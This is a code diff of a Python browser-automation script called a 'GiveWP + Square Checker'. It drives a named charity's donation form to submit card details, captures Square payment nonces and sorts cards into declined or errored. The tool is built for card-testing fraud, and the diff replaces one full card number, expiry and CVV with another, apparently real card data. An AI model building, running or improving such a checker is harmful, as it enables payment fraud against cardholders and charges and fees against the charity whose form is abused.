@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # ============================================================
 #  main.py — GiveWP + Square Checker (final)
-#  ============================================================
+# ============================================================
 
 import asyncio
 import os
@@ -16,7 +16,7 @@ except ImportError:
     async_playwright = None
     HAS_PLAYWRIGHT = False
 
-TEST_CARD = "4607530011376949|04|2030|929"
+TEST_CARD = "4272990000864939|07|31|980"
 DEFAULT_URL = "https://www.andrewscenter.com/donate/"
 
 
@@ -53,7 +53,7 @@ class GiveWPSquareChecker:
 
         async with async_playwright() as pw:
             if ws_endpoint:
-                self._log(f"connecting to remote browser")
+                self._log("connecting to remote browser")
                 browser = await pw.chromium.connect(ws_endpoint)
             else:
                 launch_args = [
@@ -143,7 +143,6 @@ class GiveWPSquareChecker:
                     await page.wait_for_timeout(500)
 
                 if not give_frame:
-                    # fallback: أي iframe
                     for f in page.frames:
                         if "givewp-route=donation-form-view" in (f.url or ""):
                             give_frame = f
@@ -160,7 +159,6 @@ class GiveWPSquareChecker:
                 # ============================================
                 self._log("=== STEP 0: amount ===")
 
-                # تأكد إننا في Step 0
                 try:
                     step0_visible = await give_frame.evaluate("""
                         () => {
@@ -177,7 +175,6 @@ class GiveWPSquareChecker:
                 except Exception as e:
                     self._log(f"step0 check error: {e}")
 
-                # املأ amount (React needs proper events)
                 amount_filled = False
                 for sel in [
                     'input#amount-custom',
@@ -189,10 +186,8 @@ class GiveWPSquareChecker:
                             await loc.scroll_into_view_if_needed()
                             await loc.click()
                             await give_frame.wait_for_timeout(200)
-                            # امسح القيمة القديمة
                             await loc.fill("")
                             await give_frame.wait_for_timeout(200)
-                            # اكتب الجديدة حرف حرف
                             await loc.type(amount, delay=50)
                             await give_frame.wait_for_timeout(500)
                             amount_filled = True
@@ -204,7 +199,6 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(1500)
 
-                # اضغط Donate now
                 self._log("clicking Donate now → step 1")
                 clicked = False
                 for sel in [
@@ -226,7 +220,6 @@ class GiveWPSquareChecker:
                         self._log(f"click error: {e}")
                         continue
 
-                # استنى Step 1 يظهر
                 self._log("waiting for step 1...")
                 step1_loaded = False
                 for i in range(20):
@@ -276,7 +269,6 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(1500)
 
-                # اضغط Continue
                 self._log("clicking Continue → step 2")
                 for sel in [
                     'button[type="submit"]:has-text("Continue")',
@@ -294,7 +286,6 @@ class GiveWPSquareChecker:
                     except Exception:
                         continue
 
-                # استنى Step 2
                 self._log("waiting for step 2...")
                 for i in range(20):
                     await give_frame.wait_for_timeout(1000)
@@ -324,7 +315,6 @@ class GiveWPSquareChecker:
                 # ============================================
                 self._log("=== STEP 2: address ===")
 
-                # country
                 try:
                     await give_frame.select_option('select[name="country"]', "US", timeout=5000)
                     self._log("country = US")
@@ -333,7 +323,6 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(2000)
 
-                # address
                 for sel, val, label in [
                     ('input[name="address1"]', address1, "address1"),
                     ('input[name="address2"]', address2, "address2"),
@@ -351,7 +340,6 @@ class GiveWPSquareChecker:
                     except Exception as e:
                         self._log(f"{label} error: {e}")
 
-                # state (autocomplete="address-level1")
                 try:
                     state_sel = give_frame.locator('select[autocomplete="address-level1"]').first
                     if await state_sel.count() > 0:
@@ -362,7 +350,6 @@ class GiveWPSquareChecker:
 
                 await give_frame.wait_for_timeout(1000)
 
-                # gateway
                 try:
                     await give_frame.check('input#square', timeout=5000)
                     self._log("gateway = square")
@@ -398,8 +385,11 @@ class GiveWPSquareChecker:
                             loc = card_frame.locator(sel).first
                             if await loc.count() > 0:
                                 await loc.click()
-                                await card_frame.wait_for_timeout(100)
-                                await loc.type(value, delay=30)
+                                await card_frame.wait_for_timeout(200)
+                                await loc.type(value, delay=50)
+                                await card_frame.wait_for_timeout(200)
+                                await loc.blur()
+                                await card_frame.wait_for_timeout(500)
                                 self._log(f"{label} filled")
                                 return True
                         except Exception:
@@ -418,14 +408,12 @@ class GiveWPSquareChecker:
                 self._log("=== waiting for nonce ===")
 
                 nonce_found = False
-                for i in range(30):
+                for i in range(60):
                     await give_frame.wait_for_timeout(1000)
-                    # شوف لو nonce ظهر في الـ network
                     if captured["nonce"]:
                         self._log(f"nonce captured: {captured['nonce'][:40]}...")
                         nonce_found = True
                         break
-                    # أو لو ظهر في form
                     try:
                         val = await give_frame.evaluate("""
                             () => {
@@ -447,9 +435,30 @@ class GiveWPSquareChecker:
                         pass
 
                 if not nonce_found:
-                    self._log("WARNING: no nonce after 30s")
+                    # جرب تشوف لو فيه error ظاهر في الـ card iframe
+                    try:
+                        card_error = await card_frame.evaluate("""
+                            () => {
+                                const errors = document.querySelectorAll('[class*="error" i], [class*="invalid" i]');
+                                const msgs = [];
+                                errors.forEach(e => {
+                                    const t = (e.innerText || '').trim();
+                                    if (t) msgs.push(t);
+                                });
+                                return msgs;
+                            }
+                        """)
+                        if card_error:
+                            self._log(f"card errors: {card_error}")
+                    except Exception:
+                        pass
 
-                await give_frame.wait_for_timeout(3000)
+                    return {"ok": False, "status": "ERROR",
+                            "message": "nonce not generated - card rejected by Square SDK (check card details)",
+                            "error_code": "NONCE_FAILED",
+                            "nonce": None}
+
+                await give_frame.wait_for_timeout(2000)
 
                 # ============================================
                 # FINAL SUBMIT
@@ -528,7 +537,7 @@ class GiveWPSquareChecker:
                         self._log(f"parse error: {e}")
 
                 return {"ok": False, "status": "DECLINED",
-                        "message": "no response",
+                        "message": "no response captured",
                         "nonce": captured["nonce"]}
 
             finally:
